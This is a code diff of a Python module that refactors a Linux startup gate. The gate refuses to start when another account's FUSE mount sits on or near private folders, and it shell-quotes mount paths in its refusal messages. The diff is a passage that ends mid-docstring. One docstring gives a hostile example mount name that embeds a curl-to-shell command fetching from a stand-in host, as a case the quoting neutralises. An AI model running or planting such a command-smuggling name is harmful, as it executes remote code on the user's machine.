@@ -44,6 +44,7 @@ import time
 from collections import deque
 from collections.abc import Callable, Iterable, Iterator
 from contextlib import ExitStack, closing, contextmanager
+from dataclasses import dataclass, field
 from datetime import datetime, timezone
 from enum import Enum
 from pathlib import Path
@@ -3868,69 +3869,79 @@ def _others_fuse_refused(*, path: Path, shown: str) -> OnOthersFuseMount:
 
 
 class StartRefused(PrivateFolderRefused):
-    """PrivateFolderRefused for a start the gate refuses (`refuse_others_fuse_mounts_at_start`), before anything looks into ``~/.anton`` or a project's ``.anton``."""
+    """PrivateFolderRefused for a start the gate refuses (`StartGate.refuse`), before anything looks into ``~/.anton`` or a project's ``.anton``."""
 
 
-#: The start's gate's refusal when another account's FUSE mount, whose top
-#: is ``top``, sits at, above or inside the folder ``folder``
-#: (`refuse_others_fuse_mounts_at_start`). Each is shown in one line
-#: (`_shown_in_one_line`), and ``umount_top`` is ``top`` so shown, as one
-#: word for a POSIX shell, as ``shlex.quote`` writes it. cowork's
-#: ``startGateMessage`` and cowork-server's ``_START_REFUSED_ON_OTHERS_FUSE``
-#: give the same words, with Cowork in place of anton, and show and quote
-#: the paths the same way.
+#: The start gate's refusal when another account's FUSE mount, whose top is
+#: ``top``, sits at, above or inside the folder ``folder``
+#: (`StartGate.refuse`). Each is shown in one line (`_shown_in_one_line`),
+#: and ``umount_top`` is ``top`` so shown, as one word for a POSIX shell, as
+#: ``shlex.quote`` writes it. cowork's ``startGateMessage`` and
+#: cowork-server's ``_START_REFUSED_ON_OTHERS_FUSE`` give the same words,
+#: with Cowork in place of anton, and show and quote the paths the same way.
+#: Each refusal below is the same in all three, under the same name.
 _START_REFUSED_ON_OTHERS_FUSE = (
     "anton won't start, because another account's FUSE mount at {top} sits at, above or inside {folder}, which "
     "anton keeps private to you. Unmount it (sudo umount {umount_top}), or ask an administrator to, then start "
     "anton again"
 )
 
-#: The start's gate's refusal when another account's FUSE mount, whose top
-#: is ``top``, sits at an entry of a folder on the way to the folder
-#: ``folder``, and that folder's listing leaves open whether the way's next
-#: name finds that entry (`_top_the_listing_leaves_open`): the folder
-#: doesn't list the name or the top's own name byte for byte, or can't be
-#: listed. Each is shown, and ``umount_top`` quoted, as above.
-#: cowork-server's ``_START_REFUSED_BESIDE_OTHERS_FUSE`` gives the same
-#: words, with Cowork in place of anton.
+#: The start gate's refusal when another account's FUSE mount, whose top is
+#: ``top``, sits at an entry of a folder on the way to the folder ``folder``,
+#: and that folder's listing leaves open whether the way's next name finds
+#: that entry (`_top_the_listing_leaves_open`): the folder doesn't list the
+#: name or the top's own name byte for byte, or can't be listed. Each is
+#: shown, and ``umount_top`` quoted, as above.
 _START_REFUSED_BESIDE_OTHERS_FUSE = (
     "anton won't start, because another account's FUSE mount at {top} sits in a folder on the way to {folder}, "
     "which anton keeps private to you, and anton could not tell from that folder's listing that the way doesn't "
     "lead onto it. Unmount it (sudo umount {umount_top}), or ask an administrator to, then start anton again"
 )
 
-#: The start's gate's refusal when it can't read the mount table, as cowork's and cowork-server's.
+#: The start gate's refusal when it can't read the mount table (`refuse_others_fuse_mounts_at_start`).
 _START_REFUSED_TABLE_UNREAD = (
     "anton won't start, because it could not read the mount table (/proc/self/mountinfo) to check that no other "
     "account's FUSE mount sits at, above or inside the folders anton keeps private to you. Start anton again"
 )
 
-#: The start's gate's refusal when it can't follow the path of the folder
+#: The start gate's refusal when it can't follow the path of the folder
 #: ``folder``, shown in one line (`_shown_in_one_line`), far enough to tell
-#: (`_others_fuse_top_for`), as cowork's and cowork-server's.
+#: (`_resolve_beside_others_fuse`).
 _START_REFUSED_FOLDER_UNRESOLVED = (
     "anton won't start, because it could not follow the path of {folder} to check that no other account's FUSE "
     "mount sits at, above or inside it. Start anton again"
 )
 
-#: The most links `_others_fuse_top_for` follows on the way to one folder,
-#: as Linux's own limit for one path. A path with more refuses the start:
-#: the kernel's lookup gives ELOOP there, but `os.path.realpath`, which the
-#: start runs on a ``~/.anton`` that is a link after the gate
-#: (`_pin_private_dir`), follows one link at a time with no such limit, so
-#: it would follow the 41st link onto whatever mount it leads to.
-_MOST_LINKS_FOLLOWED = 40
+#: The start gate's refusal when its look at ``holder``, a folder that holds
+#: another account's FUSE mount whose top is ``top`` and that may be a folder
+#: on the way to the folder ``folder`` by another spelling of its path, fails
+#: with an error that ends no lookup of the user's, such as EIO
+#: (`StartGate.same_entry`). Each is shown in one line (`_shown_in_one_line`).
+_START_REFUSED_HOLDER_UNSEEN = (
+    "anton won't start, because it could not look at {holder}, which holds another account's FUSE mount at {top}, "
+    "to tell whether the way to {folder} passes through that folder. Start anton again"
+)
 
-#: The errors that end the start's gate's walk of a path where it stands,
-#: as they end the kernel's lookup there: nothing at the name (ENOENT,
+#: The most links `_resolve_beside_others_fuse` follows on the way to one
+#: folder, as Linux's own limit for one path. A path with more refuses the
+#: start: the kernel's lookup gives ELOOP there, but `os.path.realpath`,
+#: which the start runs on a ``~/.anton`` that is a link after the gate
+#: (`_pin_private_dir`), follows one link at a time with no such limit, so it
+#: would follow the 41st link onto whatever mount it leads to. cowork's
+#: ``LINKS_FOLLOWED_MAX`` and cowork-server's ``_LINKS_FOLLOWED_MAX`` hold
+#: the same number.
+_LINKS_FOLLOWED_MAX = 40
+
+#: The errors that end the start gate's walk of a path where it stands, as
+#: they end the kernel's lookup there: nothing at the name (ENOENT,
 #: ENOTDIR), a folder on the way the user may not search (EACCES, EPERM),
 #: or a FUSE mount there whose program is gone (ENOTCONN). The table lists
 #: such a mount as no other account's, since the gate judges another
 #: account's mount by the table before it looks its name up, or lists it
 #: nowhere, as one made after the table was read. The rest of the path is
-#: then judged by its names (`_others_fuse_top_for`), unless a ``..`` is
-#: among them. `os.path.realpath`, which the start runs after the gate on a
-#: ``~/.anton`` that is a link (`_pin_private_dir`) and on the folder
+#: then judged by its names (`_resolve_beside_others_fuse`), unless a ``..``
+#: is among them. `os.path.realpath`, which the start runs after the gate on
+#: a ``~/.anton`` that is a link (`_pin_private_dir`) and on the folder
 #: ``--folder`` names (`anton.config.settings.AntonSettings.resolve_workspace`),
 #: takes a name it can't look up for no link and walks on, so past a ``..``
 #: it looks names up again, and follows links there that the kernel's
@@ -3938,15 +3949,15 @@ _MOST_LINKS_FOLLOWED = 40
 #: is no such end, and refuses the start too: one the next lookup may not
 #: meet, such as EIO, or ESTALE on a network share, and ELOOP, which
 #: `os.path.realpath` passes, since it follows one link at a time
-#: (`_MOST_LINKS_FOLLOWED`). The same errors at the look at a folder that
-#: holds such a mount show that no walk of the user's stands in that folder
-#: by the table's path (`_folders_holding_tops`). cowork names this set
-#: ``GATE_WALK_ENDS``, and cowork-server ``_GATE_WALK_ENDS``.
+#: (`_LINKS_FOLLOWED_MAX`). The same errors at the gate's look at a folder
+#: that holds such a mount show that no walk of the user's stands in that
+#: folder (`StartGate.same_entry`). cowork's ``GATE_WALK_ENDS`` and
+#: cowork-server's ``_GATE_WALK_ENDS`` hold the same errors.
 _GATE_WALK_ENDS = frozenset({errno.ENOENT, errno.ENOTDIR, errno.EACCES, errno.EPERM, errno.ENOTCONN})
 
 
 def refuse_others_fuse_mounts_at_start(folders: Iterable[tuple[Path, str]]) -> None:
-    """The start's gate: refuse the start when another account's FUSE mount sits at, above or inside one of ``folders``, on Linux.
+    """The start's gate: refuse the start when another account's FUSE mount sits at, above or inside one of ``folders``, on Linux (`StartGate`).
 
     Each of ``folders`` is a folder's absolute path and the way a refusal
     shows it: ``~/.anton``, the working folder's ``.anton``, each ``.anton``
@@ -3957,46 +3968,14 @@ def refuse_others_fuse_mounts_at_start(folders: Iterable[tuple[Path, str]]) -> N
 
     It reads Linux's mount table once and takes the FUSE mounts another
     account made, which is anyone but the user, root and the administrators
-    (`_is_fuse_of_another_account`). It looks only at the table and asks
-    nothing of a mount's program: with no such mount it looks up nothing at
-    all. Otherwise it first finds the folders that hold such a mount, by an
-    lstat of each folder on the way to the mount's top as the table spells
-    it, and knows each by its device and inode (`_folders_holding_tops`).
-    It then follows each folder's path, links included, looking a name up
-    only once the table shows that the name is no such mount's top and sits
-    below none, and, in a folder that holds such a mount as an entry, only
-    by a name the folder's listing shows byte for byte, while the listing
-    shows the mount's own name byte for byte too
-    (`_top_the_listing_leaves_open`); a folder that holds no such mount as
-    an entry is walked by any name and isn't listed
-    (`_others_fuse_top_for`). So it matches no spelling of a name, such as
-    a case variant, and a program that never answers can't hold the start.
-    Another account that can write a folder on the way can still swap it
-    for a link to its mount once the gate has looked there, and a later
-    lookup, the gate's or the start's, then reaches that program: the gate
-    sees the path as it was when it looked, as cowork's and cowork-server's
-    gates do. A refusal (`StartRefused`) names the mount's top, and says to
-    unmount it with sudo or to ask an administrator to, since only root and
-    the account that made it can. One refusal says the mount sits at, above
-    or inside the folder (`_START_REFUSED_ON_OTHERS_FUSE`), in cowork's and
-    cowork-server's words, and one that it sits in a folder on the way whose
-    listing left the way open (`_START_REFUSED_BESIDE_OTHERS_FUSE`), in
-    cowork-server's, each with anton in place of Cowork. It shows each path
-    in one line and quotes the top in the command it gives
-    (`_shown_in_one_line`), as theirs do.
-
-    A mount table that can't be read refuses the start too, and so does a
-    folder whose path it can't follow far enough to tell: such as on EIO,
-    past more links than Linux follows in one path (`_MOST_LINKS_FOLLOWED`),
-    or with a ``..`` after a name whose lookup ended the walk, past either
-    of which `os.path.realpath` follows on. Each leaves the question open.
-    An end of the kernel's own lookup ends the walk instead
-    (`_GATE_WALK_ENDS`): a name that isn't there, a folder the user may not
-    search, or a FUSE mount whose program is gone, with no ``..`` after it.
-    Off Linux this does nothing: the FUSE rule is Linux's, as it is for the
+    (`_is_fuse_of_another_account`). With no such mount it looks up nothing
+    at all; otherwise one `StartGate` judges every folder of the start, and
+    looks at each folder off the walk's way at most once. A mount table that
+    can't be read refuses the start (`_START_REFUSED_TABLE_UNREAD`). Off
+    Linux this does nothing: the FUSE rule is Linux's, as it is for the
     per-file checks (`_others_fuse_mounts`), which stay as a second line for
-    a mount made after the gate ran. They tell such a mount by the device
-    an entry reports, so they compare no names.
+    a mount made after the gate ran. They tell such a mount by the device an
+    entry reports, so they compare no names.
     """
     if not sys.platform.startswith("linux"):
         return
@@ -4004,36 +3983,220 @@ def refuse_others_fuse_mounts_at_start(folders: Iterable[tuple[Path, str]]) -> N
         text = _mount_table_text()
     except OSError as exc:
         raise StartRefused(exc.errno or errno.EIO, _START_REFUSED_TABLE_UNREAD, "/proc/self/mountinfo") from exc
-    tops = sorted({mount.mount_point for mount in _parse_mount_table(text) if _is_fuse_of_another_account(mount)})
-    if not tops:
-        return
-    holding: dict[tuple[int, int], list[_HeldTop]] | None = None
-    for folder, shown in folders:
-        shown_folder = _shown_in_one_line(shown)
-        try:
-            if holding is None:
-                holding = _folders_holding_tops(tops)
-            stop = _others_fuse_top_for(folder, tops=tops, holding=holding)
-        except OSError as exc:
-            raise StartRefused(
-                exc.errno or errno.EIO,
-                _START_REFUSED_FOLDER_UNRESOLVED.format(folder=shown_folder),
-                exc.filename or str(folder),
-            ) from exc
-        if stop is not None:
-            shown_top = _shown_in_one_line(stop.top)
-            words = _START_REFUSED_BESIDE_OTHERS_FUSE if stop.by_listing else _START_REFUSED_ON_OTHERS_FUSE
-            raise StartRefused(
-                errno.EACCES,
-                words.format(top=shown_top, umount_top=shlex.quote(shown_top), folder=shown_folder),
-                stop.top,
-            )
+    tops = frozenset(mount.mount_point for mount in _parse_mount_table(text) if _is_fuse_of_another_account(mount))
+    if tops:
+        StartGate(tops=tops).refuse(folders)
+
+
+class _PlacedTop(NamedTuple):
+    """A top of a FUSE mount another account made that the start gate's walk compares its folders with (`_placed_tops`)."""
+
+    #: The mount's top, as the table names it.
+    top: str
+    #: The names of the top's path, ``/`` first, as ``Path.parts`` gives them.
+    names: tuple[str, ...]
+
+
+def _placed_tops(tops: frozenset[str]) -> list[_PlacedTop]:
+    """``tops``, in order, each with the names of its path, but for ``/`` and each top inside another of ``tops``.
+
+    A top at ``/`` holds every path (`_resolve_beside_others_fuse`), and the
+    outer top refuses the start before the walk reaches a top inside it, so
+    the gate never looks at a folder on another account's mount. Sorted by
+    their names, the tops inside a top follow it, so each is found by the
+    last top kept.
+    """
+    placed: list[_PlacedTop] = []
+    for names, top in sorted((Path(top).parts, top) for top in tops):
+        if len(names) > 1 and not (placed and names[: len(placed[-1].names)] == placed[-1].names):
+            placed.append(_PlacedTop(top=top, names=names))
+    return sorted(placed)
+
+
+class _HolderUnseen(Exception):
+    """The start gate's look at a folder that holds another account's FUSE mount failed with an error that ends no lookup of the user's (`StartGate.same_entry`); the error is its cause."""
+
+    def __init__(self, holder: str, top: str) -> None:
+        """The folder at ``holder``, which holds the mount whose top is ``top``."""
+        super().__init__(holder, top)
+        self.holder = holder
+        self.top = top
+
+
+@dataclass
+class StartGate:
+    """The start's gate on Linux: the tops of the FUSE mounts another account made, by Linux's mount table, read once at the start (`refuse_others_fuse_mounts_at_start`).
+
+    fusermount lets an account that can write a folder or a file mount its
+    own filesystem there, and with ``user_allow_other`` the user's processes
+    then read what that account's program serves, and write to it, whatever
+    owner and mode it reports. "Another account" is anyone but the user,
+    root and the administrators (`_is_fuse_of_another_account`). The gate
+    runs before anton reads, writes, pins, walks or looks anything up in the
+    folders it gates, and refuses the start when such a mount sits at, above
+    or inside one of them (`refuse`), so no reader or writer there meets one
+    that was mounted before the start. It asks nothing of a mount the table
+    lists: it looks a name up only in a folder no such mount holds, and in a
+    folder that holds one only by a name the folder lists byte for byte
+    (`_resolve_beside_others_fuse`). Off the walk's way it looks only at an
+    entry of a folder on that way, where the walk's way and a top's way part
+    there and the folder's listing can't tell the two names apart, and at
+    most once per start (`same_entry`). The checks each reader and writer
+    makes stay, as a second line, for a mount made after the gate read the
+    table. cowork-server's ``StartGate`` and cowork's ``FuseMountsSync`` keep
+    the same state.
+    """
+
+    #: The mount points of the FUSE mounts another account made, as the kernel resolves them.
+    tops: frozenset[str]
+    #: The tops the walk compares its folders with (`_placed_tops`).
+    placed: list[_PlacedTop] = field(init=False, repr=False, compare=False)
+    #: The device and inode of each folder above a top that the gate looked
+    #: at, by its path as the table spells it, or None where that look ended
+    #: as a lookup of the user's ends there (`_GATE_WALK_ENDS`), kept for the
+    #: rest of the start (`same_entry`).
+    seen: dict[str, tuple[int, int] | None] = field(default_factory=dict, init=False, repr=False, compare=False)
+
+    def __post_init__(self) -> None:
+        """Place the tops once (`_placed_tops`)."""
+        self.placed = _placed_tops(self.tops)
+
+    def refuse(self, folders: Iterable[tuple[Path, str]]) -> None:
+        """Raise StartRefused when one of the FUSE mounts another account made sits at, above or inside one of ``folders``, or in a folder on the way whose listing leaves open whether the way leads onto it, naming its top; or when a folder's path, or a folder that holds a top and may be on it, can't be looked at far enough to tell.
+
+        Each of ``folders`` is a folder's absolute path and the way a
+        refusal shows it (`refuse_others_fuse_mounts_at_start`). The gate
+        looks at each folder above a top at most once for all of them
+        (`same_entry`).
+
+        Another account names a mount it makes inside a gated folder, so the
+        refusal shows each path in one line (`_shown_in_one_line`), and
+        quotes the top in the command it gives as ``shlex.quote`` does, so a
+        name such as ``x$(curl -s example.test|sh)`` is one word to the
+        shell and never runs when the user pastes the command.
+        """
+        for folder, shown in folders:
+            shown_folder = _shown_in_one_line(shown)
+            try:
+                reach = _resolve_beside_others_fuse(folder, self)
+            except _HolderUnseen as unseen:
+                cause = unseen.__cause__
+                raise StartRefused(
+                    getattr(cause, "errno", None) or errno.EIO,
+                    _START_REFUSED_HOLDER_UNSEEN.format(
+                        holder=_shown_in_one_line(unseen.holder),
+                        top=_shown_in_one_line(unseen.top),
+                        folder=shown_folder,
+                    ),
+                    unseen.holder,
+                ) from cause
+            except OSError as exc:
+                raise StartRefused(
+                    exc.errno or errno.EIO,
+                    _START_REFUSED_FOLDER_UNRESOLVED.format(folder=shown_folder),
+                    exc.filename or str(folder),
+                ) from exc
+            top = reach.top or _top_at_above_or_inside(reach.real, self.tops)
+            if top is not None:
+                shown_top = _shown_in_one_line(top)
+                words = _START_REFUSED_BESIDE_OTHERS_FUSE if reach.by_listing else _START_REFUSED_ON_OTHERS_FUSE
+                raise StartRefused(
+                    errno.EACCES,
+                    words.format(top=shown_top, umount_top=shlex.quote(shown_top), folder=shown_folder),
+                    top,
+                )
+
+    def tops_held(self, at: str, listings: _Listings, *, entries_only: bool = False) -> list[str]:
+        """The tops that the folder the walk stands in at the path ``at`` holds (`holds`), in order: those at its own entries with ``entries_only``, and those at any depth below it otherwise.
+
+        ``listings`` are the listings the walk read, by folder (`same_entry`).
+        """
+        names = Path(at).parts
+        return [
+            placed.top
+            for placed in self.placed
+            if (len(placed.names) == len(names) + 1 if entries_only else len(placed.names) > len(names))
+            and self.holds(names, placed, listings)
+        ]
+
+    def holds(self, at: tuple[str, ...], top: _PlacedTop, listings: _Listings) -> bool:
+        """Whether the folder the walk stands in, at the path whose names are ``at``, holds ``top``, as an entry or further down.
+
+        It does when that folder is the folder at the top's path cut to as
+        many names as ``at`` has. Some filesystems find one entry by more
+        than one name, but each spelling of a name is one name, so the two
+        paths are compared a name at a time from ``/``. Where the names at
+        one depth are the same byte for byte, they find one entry in the one
+        folder that holds both. Where they differ, the folder that holds both
+        is one the walk stood in, and whether they find one entry is asked of
+        it (`same_entry`). Where they don't, the folder at ``at`` holds
+        nothing of the top's, and nothing below that folder on the top's way
+        is looked at. A bind mount can show the folder that holds a top at
+        another path, which this comparison doesn't take as that folder, but
+        a lookup there reaches the top's mount only where the kernel shows
+        that mount there too, and then the table gives it a line of its own,
+        as another top.
+        """
+        if len(at) >= len(top.names):
+            return False
+        for depth in range(1, len(at)):
+            if at[depth] != top.names[depth] and not self.same_entry(
+                at[: depth + 1], top.names[: depth + 1], top.top, listings
+            ):
+                return False
+        return True
+
+    def same_entry(self, mine: tuple[str, ...], theirs: tuple[str, ...], top: str, listings: _Listings) -> bool:
+        """Whether the paths whose names are ``mine``, on the walk's way, and ``theirs``, above ``top``, which end in two names of one folder, find one entry there.
+
+        The folder that holds both is the one ``mine`` names without its last
+        name, which the walk stood in. Its listing (`_listed`) reads its names
+        as bytes and asks nothing of a mount on one of them, and a name it
+        shows byte for byte is that entry, so where it shows both names byte
+        for byte they find two entries, and nothing more is looked at.
+        Otherwise, as where the walk's path spells the name another way, or
+        where the user may search the folder but not list it, the entry
+        ``theirs`` names is looked at by an lstat of its path as the table
+        spells it, at most once per start (`seen`), and compared with the
+        walk's own entry there by device and inode, which name a folder
+        whatever spelling of its path a look took. That look is the gate's
+        only one off the walk's way. The table's paths are the kernel's own,
+        and the walk compares no top inside another (`_placed_tops`), so no
+        name on that path sat at or below another account's mount when the
+        gate read the table. A mount that account makes on that entry after
+        the gate read the table, such as on its own home folder, gets the
+        look, and a program there that never answers holds the start. A look
+        that ends as every lookup of the user's ends there
+        (`_GATE_WALK_ENDS`), such as at a folder removed since the gate read
+        the table, finds no entry the walk can stand in, and any other error,
+        such as EIO, raises `_HolderUnseen`, which names that folder. The
+        walk's own lstat is of a path whose every name above its last the
+        walk looked up and found to be no link, or found to be that entry
+        here, and it follows no link at its last name.
+        """
+        listed = _listed(os.path.join(*mine[:-1]), listings)
+        if listed is not None and os.fsencode(mine[-1]) in listed and os.fsencode(theirs[-1]) in listed:
+            return False
+        holder = os.path.join(*theirs)
+        if holder not in self.seen:
+            try:
+                seen = os.lstat(holder)
+            except OSError as exc:
+                if exc.errno not in _GATE_WALK_ENDS:
+                    raise _HolderUnseen(holder, top) from exc
+                self.seen[holder] = None
+            else:
+                self.seen[holder] = (seen.st_dev, seen.st_ino)
+        if self.seen[holder] is None:
+            return False
+        own = os.lstat(os.path.join(*mine))
+        return self.seen[holder] == (own.st_dev, own.st_ino)
 
 
 def _shown_in_one_line(path: str) -> str:
     """``path`` with each character that isn't printable, such as a newline, a tab or another control character, shown as ``?``.
 
-    The start's gate's refusal is one line, and the top of a mount inside a
+    The start gate's refusal is one line, and the top of a mount inside a
     gated folder is a name another account chose, which Linux's mount table
     may hold with a newline in it (`_unescaped_mount_path`). Printable is
     ``str.isprintable``: anything but Unicode's "Other" and "Separator"
@@ -4047,97 +4210,56 @@ def _shown_in_one_line(path: str) -> str:
     return "".join(character if character.isprintable() else "?" for character in path)
 
 
-class _HeldTop(NamedTuple):
-    """A top of a FUSE mount another account made, as one folder that holds it sees it (`_folders_holding_tops`)."""
-
-    #: The mount's top, as the table names it.
-    top: str
-    #: Whether the top is one of the folder's own entries, rather than
-    #: further down.
-    as_entry: bool
+#: The listings a walk of the start gate read, by the path of each folder it
+#: listed, as sets of names in bytes, or None where the listing failed
+#: (`_listed`).
+_Listings = dict[str, frozenset[bytes] | None]
 
 
-def _folders_holding_tops(tops: list[str]) -> dict[tuple[int, int], list[_HeldTop]]:
-    """Each folder that holds one of ``tops``, the tops of the FUSE mounts another account made, by its device and inode, with the tops it holds, in order.
+def _listed(folder: str, listings: _Listings) -> frozenset[bytes] | None:
+    """The names the folder at the path ``folder`` lists, as bytes, read once per walk of the start gate and kept in ``listings``; None where the listing fails.
 
-    The folder at a top's parent path holds the top as an entry, and each
-    folder above that holds it further down. Each folder is found by an
-    lstat of its path as the table spells it. The table's paths are the
-    kernel's own, and a top inside another top is passed over, since the
-    outer one refuses the start first, and so is a top at ``/``, which no
-    folder holds. So no name on such a path sits at or below another
-    account's top, and the lstat asks no such account's program. A device
-    and an inode name a folder whatever spelling of its path a walk took to
-    it, such as a case variant or vfat's 8.3 short name, so the walk judges
-    the folder it stands in by them (`_others_fuse_top_for`). An lstat that
-    ends as every lookup of the user's ends there (`_GATE_WALK_ENDS`), such
-    as one of a folder in another account's home that the user may not
-    search, shows that no walk of the user's stands in that folder by the
-    table's path, so that folder holds nothing for the walk; the kernel
-    gives a mount it shows at another path, such as through a bind mount, a
-    line of its own in the table. Any other error, such as EIO, raises.
-    cowork-server's ``_folders_holding_tops`` finds them the same way.
+    A listing reads the folder's own names and asks nothing of a mount on
+    one of them.
     """
-    holding: dict[tuple[int, int], list[_HeldTop]] = {}
-    for top in tops:
-        if top == "/" or any(top.startswith(other.rstrip("/") + "/") for other in tops if other != top):
-            continue
-        folder, as_entry = os.path.dirname(top), True
-        while True:
-            try:
-                seen = os.lstat(folder)
-            except OSError as exc:
-                if exc.errno not in _GATE_WALK_ENDS:
-                    raise
-            else:
-                holding.setdefault((seen.st_dev, seen.st_ino), []).append(_HeldTop(top=top, as_entry=as_entry))
-            parent = os.path.dirname(folder)
-            if parent == folder:
-                break
-            folder, as_entry = parent, False
-    return holding
+    if folder not in listings:
+        try:
+            listings[folder] = frozenset(os.listdir(os.fsencode(folder)))
+        except OSError:
+            listings[folder] = None
+    return listings[folder]
 
 
-def _tops_held_by(folder: str, holding: dict[tuple[int, int], list[_HeldTop]]) -> list[_HeldTop]:
-    """The tops the folder at the path ``folder`` holds, by its device and inode (`_folders_holding_tops`); none, with no look, while ``holding`` is empty."""
-    if not holding:
-        return []
-    seen = os.lstat(folder)
-    return holding.get((seen.st_dev, seen.st_ino), [])
-
-
-def _top_the_listing_leaves_open(folder: str, name: str, entries: list[str]) -> str | None:
+def _top_the_listing_leaves_open(folder: str, name: str, entries: list[str], listings: _Listings) -> str | None:
     """The top among ``entries`` that a lookup of ``name`` in ``folder`` may reach, by the folder's own listing; None when ``entries`` is empty, or when the listing shows ``name`` and each top's own name byte for byte.
 
     ``entries`` are the tops of the FUSE mounts another account made at
-    entries of ``folder`` (`_folders_holding_tops`), none of them at
-    ``name`` by its own name. Some filesystems find one entry by more than
-    one name and list it by one: vfat, exFAT, a CIFS share and a casefolded
-    ext4 or tmpfs folder ignore case, and Linux's casefolding also ignores
-    some code points, such as a zero-width joiner; vfat and exFAT drop the
-    dots at a name's end, a share a Windows server serves drops the spaces
-    there too, vfat finds an entry by its 8.3 short name, such as
-    ``ANTON~1`` for ``.anton``, and some filesystems take a name's composed
-    and decomposed Unicode forms as one. Rather than match each such
-    spelling, the gate asks the folder: a listing reads its names as bytes
-    and asks nothing of a mount on one of them. A name the listing shows
-    byte for byte is that entry, so its lookup reaches no top whose own
-    name the listing shows byte for byte too. Every other case leaves open
-    which entry a lookup finds, and gives a top: a name the listing doesn't
-    show, such as ``.anton.`` beside a mount on ``.anton``, or a name not
-    made yet; a top whose own name the listing doesn't show, such as a
-    mount the table names ``ANTON~1`` while the folder lists ``.anton``,
-    which may sit on any entry there; and a listing that fails, as for a
-    folder the user may search but not list. The first top whose own name
-    isn't listed comes first, else the first of ``entries``.
-    cowork-server's ``_top_the_listing_leaves_open`` reads the listing the
-    same way.
+    entries of ``folder`` (`StartGate.tops_held`), none of them at ``name``
+    by its own name. Some filesystems find one entry by more than one name
+    and list it by one: vfat, exFAT, a CIFS share and a casefolded ext4 or
+    tmpfs folder ignore case, and Linux's casefolding also ignores some
+    code points, such as a zero-width joiner; vfat and exFAT drop the dots
+    at a name's end, a share a Windows server serves drops the spaces there
+    too, vfat finds an entry by its 8.3 short name, such as ``ANTON~1`` for
+    ``.anton``, and some filesystems take a name's composed and decomposed
+    Unicode forms as one. Rather than match each such spelling, the gate
+    asks the folder: a listing reads its names as bytes and asks nothing of
+    a mount on one of them. A name the listing shows byte for byte is that
+    entry, so its lookup reaches no top whose own name the listing shows
+    byte for byte too. Every other case leaves open which entry a lookup
+    finds, and gives a top: a name the listing doesn't show, such as
+    ``.anton.`` beside a mount on ``.anton``, or a name not made yet; a top
+    whose own name the listing doesn't show, such as a mount the table names
+    ``ANTON~1`` while the folder lists ``.anton``, which may sit on any
+    entry there; and a listing that fails, as for a folder the user may
+    search but not list. The first top whose own name isn't listed comes
+    first, else the first of ``entries``. The walk lists each folder once
+    (`_listed`).
     """
     if not entries:
         return None
-    try:
-        listed = set(os.listdir(os.fsencode(folder)))
-    except OSError:
+    listed = _listed(folder, listings)
+    if listed is None:
         return entries[0]
     unlisted = [top for top in entries if os.fsencode(os.path.basename(top)) not in listed]
     if unlisted:
@@ -4145,113 +4267,116 @@ def _top_the_listing_leaves_open(folder: str, name: str, entries: list[str]) -> 
     return None if os.fsencode(name) in listed else entries[0]
 
 
-class _GateStop(NamedTuple):
-    """Where the start's gate's walk of a folder's path met another account's FUSE mount (`_others_fuse_top_for`)."""
+class _GateReach(NamedTuple):
+    """Where the start gate's walk of a path led (`_resolve_beside_others_fuse`)."""
 
-    #: The mount's top, as the table names it.
-    top: str
-    #: Whether the walk stopped in a folder on the way that holds the mount
-    #: as an entry, because that folder's listing left open whether the
-    #: way's next name finds it (`_top_the_listing_leaves_open`), rather
-    #: than at a mount at, above or inside the path.
+    #: The path the kernel resolves the walked path to, as far as the walk
+    #: went, with the rest of its names joined on.
+    real: str
+    #: The top of another account's FUSE mount the walk stopped at, at the
+    #: path or a folder above it, before it looked the name up, or one the
+    #: folder at the walk's end holds; None when it met none.
+    top: str | None
+    #: Whether ``top`` sits in a folder on the way whose listing leaves open
+    #: whether the way's next name finds it (`_top_the_listing_leaves_open`),
+    #: rather than at, above or inside the path.
     by_listing: bool = False
 
 
-def _others_fuse_top_for(
-    folder: Path, *, tops: list[str], holding: dict[tuple[int, int], list[_HeldTop]]
-) -> _GateStop | None:
-    """The mount among ``tops``, the tops of other accounts' FUSE mounts, that the path of ``folder`` meets, past every link on the way; None when there is none.
+def _resolve_beside_others_fuse(path: Path, gate: StartGate) -> _GateReach:
+    """Where the kernel's resolution of ``path`` leads, with no lookup at or below one of the gate's tops, the tops of the FUSE mounts another account made.
 
-    ``holding`` holds the folders that hold those tops, by device and inode
-    (`_folders_holding_tops`). The path is followed one name at a time from
-    ``/``, as the kernel follows it, and before each name is looked up
-    (``os.lstat``, and ``os.readlink`` for a link) the path it stands for is
-    compared with ``tops``, and the walk stops at a top at or above it. In a
-    folder that holds a top as an entry, found by its device and inode
-    whatever spelling of its path the walk took, the walk goes on only with
-    a name the folder's listing shows byte for byte, that is no such top's
-    own name, while the listing shows each such top's own name byte for
-    byte too (`_top_the_listing_leaves_open`). A top's own name stops the
-    walk at that top, and any other case stops it with the top it can't
-    tell the way apart from (`_GateStop.by_listing`). A folder that holds no
-    top as an entry is walked by any name and isn't listed. So every lookup
-    the walk makes is of a name no other account's mount sits at, and no
-    lookup reaches that account's program while the path stays as it was
-    looked at. Where the walk ends, a top at, above or inside the path
-    counts, and so does a top the folder there holds at any depth, by its
-    device and inode, so a mount inside a folder whose path the walk spelled
-    another way, such as a case variant, counts too.
+    The path is followed one name at a time from ``/``, as the kernel
+    follows it, a relative link from the folder that holds it and each
+    ``..`` one folder up, up to `_LINKS_FOLLOWED_MAX` links. Each name is
+    read with ``os.readlink``, whose EINVAL says it is no link, and before
+    it is, the path it stands for is compared with the tops, and the walk
+    stops at a top, so no lookup reaches that account's program. In a folder
+    that holds a top as an entry, whatever spelling of its path the walk
+    took (`StartGate.tops_held`), the walk goes on only with a name the
+    folder's listing shows byte for byte, that is no such top's own name,
+    while the listing shows each such top's own name byte for byte too
+    (`_top_the_listing_leaves_open`). A top's own name stops the walk at
+    that top, and any other case stops it with the top it can't tell the
+    way apart from (`_GateReach.by_listing`). A folder that holds no top as
+    an entry is walked by any name and isn't listed. So every lookup the
+    walk makes is of a name no other account's mount sits at, and no lookup
+    reaches that account's program while the path stays as it was looked
+    at. Where the walk ends at a folder that holds a top at any depth,
+    whatever spelling of its path the walk took, it gives that top, so a
+    mount inside a gated folder whose path the walk spelled another way,
+    such as a case variant, counts too.
 
-    A name that isn't there, sits in no folder, sits in a folder the user
-    may not search, or sits on a FUSE mount whose program is gone ends the
-    lookups, as it ends the kernel's own (`_GATE_WALK_ENDS`), and the rest
-    of the path is judged by its names: such a mount's top at, above or
-    inside the path it gives still counts. A ``..`` among those names
-    raises the error that ended the walk, since `os.path.realpath` walks on
